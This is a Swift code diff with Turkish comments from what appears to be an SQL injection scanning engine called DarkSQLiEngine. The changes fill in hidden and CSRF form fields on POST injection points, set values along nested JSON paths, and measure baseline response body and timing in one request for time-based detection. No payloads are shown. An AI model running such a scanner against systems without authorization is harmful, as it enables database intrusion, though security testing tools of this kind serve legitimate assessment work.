+        // Form keşfiyle bulunan POST noktaları için, aynı formun diğer alanlarını (gizli/CSRF
+        // dahil) doğru varsayılan değerleriyle gönderiyoruz; aksi halde form sunucu tarafında
+        // eksik alan yüzünden reddedilip yanlış negatif üretebilirdi.
+        var postAlanlari = (nokta.tur == .post && !nokta.kardesAlanlar.isEmpty)
+            ? nokta.kardesAlanlar.merging(yapilandirma.postAlanlari) { mevcut, _ in mevcut }
+            : yapilandirma.postAlanlari
         var cookieler = yapilandirma.cookieler
         var basliklar = yapilandirma.ekBasliklar
         var multipartAlanlari = yapilandirma.multipartAlanlari
@@ -955,9 +1150,11 @@ actor DarkSQLiEngine {
 
     private func jsonAlaniGuncelle(_ govde: String, anahtar: String, yeniDeger: String) -> String {
         guard let veri = govde.data(using: .utf8),
-              var nesne = try? JSONSerialization.jsonObject(with: veri) as? [String: Any] else { return govde }
-        nesne[anahtar] = yeniDeger
-        guard let yeniVeri = try? JSONSerialization.data(withJSONObject: nesne),
+              var kok = try? JSONSerialization.jsonObject(with: veri) else { return govde }
+        let yol = jsonYoluAyristir(anahtar)
+        guard jsonYolundaDegerAta(&kok, yol: yol, yeniDeger: yeniDeger) else { return govde }
+        guard JSONSerialization.isValidJSONObject(kok),
+              let yeniVeri = try? JSONSerialization.data(withJSONObject: kok),
               let yeniMetin = String(data: yeniVeri, encoding: .utf8) else { return govde }
         return yeniMetin
     }
@@ -981,6 +1178,26 @@ actor DarkSQLiEngine {
     }
 
     // MARK: - Ağ yardımcıları
+
+    private struct SQLiTemelOlcum {
+        let govde: String
+        let durumKodu: Int
+        let sure: TimeInterval
+    }
+
+    /// Hem gövde (karşılaştırma için) hem de yanıt süresini (zaman tabanlı test için temel
+    /// olarak) TEK istekte ölçer. Eskiden bu üçü için 3 ayrı istek atılıyordu.
+    private func temelOlcumYap(_ istek: URLRequest?, yapilandirma: SQLiHedefYapilandirma) async -> SQLiTemelOlcum? {
+        guard let istek else { return nil }
+        guard let oturum = secilenOturum(yapilandirma.proxy) else { return nil }
+        let basla = Date()
+        guard let (veri, yanit) = try? await oturum.data(for: istek),
+              let httpYanit = yanit as? HTTPURLResponse else { return nil }
+        let sure = Date().timeIntervalSince(basla)
+        let sinirliVeri = veri.count > azamiGovdeBayt ? veri.prefix(azamiGovdeBayt) : veri
+        let govdeMetni = String(data: sinirliVeri, encoding: .utf8) ?? ""
+        return SQLiTemelOlcum(govde: govdeMetni, durumKodu: httpYanit.statusCode, sure: sure)
+    }
 
     private func istekGonderDetayli(_ istek: URLRequest?, yapilandirma: SQLiHedefYapilandirma,
                                      denemeSayisi: Int = 1) async -> (govde: String, durumKodu: Int, basliklar: [String: String])? {
